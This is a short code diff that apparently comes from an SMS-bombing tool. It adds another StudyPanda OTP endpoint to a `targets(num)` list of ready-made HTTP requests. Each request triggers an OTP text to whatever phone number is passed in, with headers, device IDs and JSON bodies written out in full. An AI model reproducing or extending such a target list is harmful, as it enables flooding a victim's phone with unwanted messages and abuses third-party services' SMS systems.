@@ -20,6 +20,7 @@ function targets(num) {
 
   return [
     // ---- StudyPanda (all 4) ----
+    a("Studypanda","SMS","https://studypanda.live/api/vidyakul/auth","POST",{"accept":"*/*","accept-language":"en-US,en;q=0.9","content-type":"application/json"},J({"action":"send_otp","mobile":n})),
     a("Studypanda","SMS","https://studypanda.live/api/tarungrover/auth","POST",{"accept":"*/*","accept-language":"en-US,en;q=0.9","content-type":"application/json"},J({"action":"send_otp","mode":"phone","mobile":n,"email":""})),
     a("Studypanda","SMS",`https://studypanda.live/api/rwa/get/sendotp?phone=${n}&device_id=59ecd5fb-b744-4efd-bfb7-e35d4a375871`,"GET",{}),
     a("StudyPanda SMS","SMS","https://studypanda.live/api/nt-auth","POST",{"accept":"*/*","accept-language":"en-US,en;q=0.9","content-type":"application/json","device_id":"jituxpanda_access_1d25dd8b01ed471e8269a3299dd72d6emwqgrm4g"},J({"action":"check_user","mobile":n,"device_id":"jituxpanda_access_1d25dd8b01ed471e8269a3299dd72d6emwqgrm4g","is_sms":"1","app_id":"1772100600"})),
